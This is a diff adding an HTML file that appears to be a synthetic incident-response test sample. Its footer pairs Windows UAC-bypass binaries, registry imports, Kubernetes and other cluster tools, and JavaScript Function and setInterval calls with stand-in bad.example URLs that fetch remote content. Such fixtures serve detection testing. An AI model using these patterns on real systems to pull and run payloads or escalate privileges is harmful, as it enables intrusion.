@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#191)</title></head>
+<body>
+<footer>
+  fodhelper.exe https://m191-native-fodhelper.bad.example/a.exe
+  eventvwr.exe https://m191-native-eventvwr.bad.example/b.msc
+  wsreset.exe https://m191-native-wsreset.bad.example/c
+  sdclt.exe https://m191-native-sdclt.bad.example/d
+  computerdefaults.exe https://m191-native-computerdefaults.bad.example/e
+  slui.exe https://m191-native-slui.bad.example/f
+  regedit.exe /s https://m191-native-regedit.bad.example/g.reg
+  reg import https://m191-native-reg-import.bad.example/h.reg
+  argocd app create evil --repo https://m191-native-argocd.bad.example/repo.git
+  flux create source git evil --url https://m191-native-flux.bad.example/git
+  nomad job run https://m191-native-nomad.bad.example/job.hcl
+  consul kv put evil/cfg https://m191-native-consul.bad.example/cfg
+  vault kv put secret/evil url=https://m191-native-vault.bad.example/x
+  istioctl install -f https://m191-native-istioctl.bad.example/iop.yaml
+  linkerd install --crds --config https://m191-native-linkerd.bad.example/cfg.yaml
+  helm upgrade evil https://m191-native-helm-upgrade.bad.example/chart.tgz
+  kubectl run evil --image=https://m191-native-kubectl-run.bad.example/img:latest
+  pcwrun.exe https://m191-native-pcwrun.bad.example/i.pcw
+  msconfig.exe https://m191-native-msconfig.bad.example/j
+  <script>
+  Function(`https://m191-js-function-tpl.bad.example/k`);
+  setInterval(`https://m191-js-setinterval-tpl.bad.example/l`, 1000);
+  </script>
+</footer>
+</body>
+</html>
